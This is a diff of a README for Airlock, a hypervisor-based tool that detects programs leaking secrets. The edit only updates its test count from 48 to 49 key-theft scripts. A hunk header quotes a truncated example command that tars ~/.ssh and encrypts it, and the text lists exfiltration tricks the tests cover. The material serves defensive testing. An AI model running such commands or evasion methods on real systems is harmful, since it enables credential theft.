@@ -35,7 +35,7 @@ $ airlock -- bash -c 'cd ~/.ssh && tar c . | openssl enc -aes-128-ctr -pbkdf2 -k
 
 Airlock can't read that message. It copies the frozen machine again, puts a longer fake key in it and runs the program once more. If the program now sends more, in step with the key, the key is what it sends.
 
-I wrote 48 scripts that each steal the key a different way, and Airlock names the key in all 48. Before this version it caught 3 of the first 36. It accused none of 33 harmless scripts, 30 of them written by another model that didn't know how Airlock decides. ([The test](#48-ways-to-steal-a-key))
+I wrote 49 scripts that each steal the key a different way, and Airlock names the key in all 49. Before this version it caught 3 of the first 36. It accused none of 33 harmless scripts, 30 of them written by another model that didn't know how Airlock decides. ([The test](#49-ways-to-steal-a-key))
 
 The virtual machine is not QEMU or Docker. `vmm.c` is a small hypervisor in about 600 lines of C on top of Linux's KVM. It boots your own installed kernel, freezes it once it is ready, and copies it with `fork()` for each run. The first run takes about 6 seconds because it boots Linux. After that, a run takes about 0.2 seconds from command to finished report (Core Ultra 7 255H).
 
@@ -78,14 +78,14 @@ The window is only pixels. The hypervisor copies the guest's screen out of its m
 5. **Ask again.** If the program opened a secret and sent something, but the secret isn't in it, Airlock runs it in fresh copies with the secret 600, 1,200 and 2,400 bytes longer, and twice with no change to see how much it varies by itself. What it sends has to grow in step. If it doesn't, bigger steps follow, because `tar` pads its output to 10 KB.
 6. **Look from outside.** The host also reads the guest's process list straight out of its memory, using the kernel's own type information. If the machine's own list leaves a process out, the report says so.
 
-## 48 ways to steal a key
+## 49 ways to steal a key
 
 `tests/ways_out.py` has them: odd ports, IPv6, UDP, hex and base32 in DNS names, mail and FTP, chunked requests, one letter per request, base85, XOR, AES, and children that wait until their parent is gone.
 
 | | before | now |
 |---|---|---|
 | the first 36, written before the fix | 3 | 36 |
-| 12 more, written to get around the fix | 7 | 12 |
+| 13 more, written to get around the fix | 7 | 13 |
 | harmless scripts accused of stealing, of 33 | 0 | 0 |
 
 I wrote the thefts myself, most of them because I expected them to get through, so 3 of 36 says more about where Airlock was weak than about the average thief. Gemini 4 Hydrogen wrote 30 of the harmless scripts. I added three that open the key and then upload random data of random size, the easiest kind to accuse by mistake. In a simulation of such programs the rule was wrong at most 3 times in 10,000.
